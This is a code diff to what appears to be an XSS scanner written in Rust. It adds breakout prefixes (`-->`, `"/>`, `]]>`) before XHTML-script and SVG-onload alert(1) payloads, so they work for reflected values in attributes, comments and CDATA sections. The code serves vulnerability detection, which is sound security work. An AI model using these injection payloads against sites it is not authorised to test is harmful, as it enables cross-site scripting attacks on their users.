@@ -3,6 +3,7 @@
 //! Extracted from the scanning hub; see `mod.rs` for the pipeline overview.
 
 use super::*;
+use crate::parameter_analysis::{DelimiterType, InjectionContext};
 
 /// Label written to `Result.inject_type` for findings produced by the scan
 /// loop. Findings under `--sxss` are prefixed so JSON / markdown / plain
@@ -430,9 +431,33 @@ pub(crate) fn get_dom_payloads(
 }
 
 /// Minimal well-formed XML payloads that activate an explicit browser
-/// namespace. These are used only after discovery observes a reflected value
-/// in an XML response whose current document has no active namespace.
-pub(crate) fn get_xml_namespace_payloads(content_type: &str) -> Vec<String> {
+/// namespace, behind what leads out of the places the value is in. These are
+/// used after discovery observes a reflected value in an XML response whose
+/// current document has no active namespace, and for a value in a CDATA section.
+pub(crate) fn get_xml_namespace_payloads(param: &Param, content_type: &str) -> Vec<String> {
+    let mut leads = Vec::new();
+    match &param.injection_context {
+        // What an HTML parser takes a CDATA section for.
+        Some(InjectionContext::Html(Some(_))) if param.in_cdata => {}
+        Some(InjectionContext::Html(Some(_))) => leads.push("-->"),
+        Some(InjectionContext::Attribute(quote) | InjectionContext::AttributeUrl(quote)) => {
+            leads.push(match quote {
+                Some(DelimiterType::SingleQuote) => "'/>",
+                _ => "\"/>",
+            });
+        }
+        _ => leads.push(""),
+    }
+    if param.in_cdata {
+        leads.push("]]>");
+    }
+    leads
+        .into_iter()
+        .flat_map(|lead| xml_payloads(content_type).map(|xml| format!("{lead}{xml}")))
+        .collect()
+}
+
+fn xml_payloads(content_type: &str) -> [String; 2] {
     let marker = crate::scanning::markers::class_marker();
     let xhtml_script = format!(
         "<script xmlns=\"http://www.w3.org/1999/xhtml\" class=\"{marker}\">alert(1)</script>"
@@ -441,10 +466,18 @@ pub(crate) fn get_xml_namespace_payloads(content_type: &str) -> Vec<String> {
         "<svg xmlns=\"http://www.w3.org/2000/svg\" onload=\"alert(1)\" class=\"{marker}\"/>"
     );
     if crate::utils::content_type_primary(content_type).as_deref() == Some("image/svg+xml") {
-        vec![svg_handler, xhtml_script]
+        [svg_handler, xhtml_script]
     } else {
-        vec![xhtml_script, svg_handler]
+        [xhtml_script, svg_handler]
     }
+}
+
+/// For a value in a CDATA section of a document that already runs script: SVG,
+/// XHTML, or an `<svg>` in an HTML page.
+pub(crate) fn cdata_payloads() -> Vec<String> {
+    xml_payloads("image/svg+xml")
+        .map(|xml| format!("]]>{xml}"))
+        .to_vec()
 }
 
 pub(crate) fn get_dom_payloads_for_context(
